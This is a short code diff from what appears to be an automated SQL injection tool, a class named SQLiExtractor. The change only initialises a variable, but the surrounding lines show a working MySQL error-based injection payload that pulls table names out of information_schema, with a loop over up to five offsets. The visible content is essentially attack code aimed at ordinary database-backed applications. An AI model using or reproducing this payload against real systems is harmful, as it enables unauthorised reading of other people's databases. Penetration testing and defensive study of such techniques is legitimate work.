@@ -576,6 +576,7 @@ class SQLiExtractor:
         ) and result["success"]:
             try:
                 # Extract table names (up to 5)
+                table_name = None
                 for i in range(5):
                     if db_type == DatabaseType.MYSQL:
                         table_payload = f"' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(0x7e,(SELECT table_name FROM information_schema.tables WHERE table_schema=database() LIMIT 1 OFFSET {i}),0x7e,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a) AND '1'='1"
